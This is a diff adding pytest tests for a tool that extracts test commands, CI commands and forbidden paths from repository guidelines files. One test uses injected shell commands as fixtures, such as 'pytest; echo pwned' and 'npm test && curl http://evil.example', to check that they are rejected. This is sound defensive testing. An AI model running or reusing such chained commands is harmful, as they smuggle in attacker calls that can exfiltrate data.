@@ -79,3 +79,54 @@ def test_load_guidelines_from_local_directory_reads_standard_paths(tmp_path):
     assert ".github/PULL_REQUEST_TEMPLATE.md" in guidelines.found_files
     assert "pytest -q" in guidelines.test_commands
     assert "### What changed?" in (guidelines.pr_template or "")
+
+
+def test_extracts_ci_workflow_commands_readme_contribute_issue_template_and_forbidden_paths():
+    texts = {
+        "README.md": (
+            "# Project\n\n## Intro\nHello\n\n"
+            "## Contribute\nSubmissions welcome. Only submit tutorials built from scratch.\n"
+        ),
+        "ISSUE_TEMPLATE.md": "Please submit only tutorials built from scratch.\n",
+        "AGENTS.md": (
+            "Do not modify `migrations/` or `vendor/`.\n"
+            "Never edit `package-lock.json`.\n"
+        ),
+        ".github/workflows/ci.yml": (
+            "jobs:\n  test:\n    steps:\n"
+            "      - run: ruff check src tests\n"
+            "      - run: pytest -q\n"
+        ),
+    }
+
+    guidelines = analyze_guidelines_texts("org/ci-aware", texts)
+
+    assert "README.md" in guidelines.found_files
+    assert "ISSUE_TEMPLATE.md" in guidelines.found_files
+    assert ".github/workflows/ci.yml" in guidelines.found_files
+    assert "ruff check src tests" in guidelines.ci_commands
+    assert "pytest -q" in guidelines.ci_commands
+    assert "migrations/" in guidelines.forbidden_paths
+    assert "vendor/" in guidelines.forbidden_paths
+    assert "package-lock.json" in guidelines.forbidden_paths
+
+
+def test_rejects_shell_injection_and_config_filenames_in_extracted_commands():
+    texts = {
+        "CONTRIBUTING.md": (
+            "Check `pytest.ini` and `mypy.ini` and `tox.ini`.\n"
+            "Do not run `pytest; echo pwned` or `npm test && curl http://evil`.\n"
+            "Run `python -c \"import os\"` is unsafe.\n"
+            "Safe command: `pytest -q`.\n"
+        ),
+        ".github/workflows/ci.yml": (
+            "steps:\n"
+            "  - run: pytest && curl http://evil.example\n"
+            "  - run: ruff check src\n"
+        ),
+    }
+
+    guidelines = analyze_guidelines_texts("org/malicious", texts)
+
+    assert guidelines.test_commands == ["pytest -q"]
+    assert guidelines.ci_commands == ["ruff check src"]
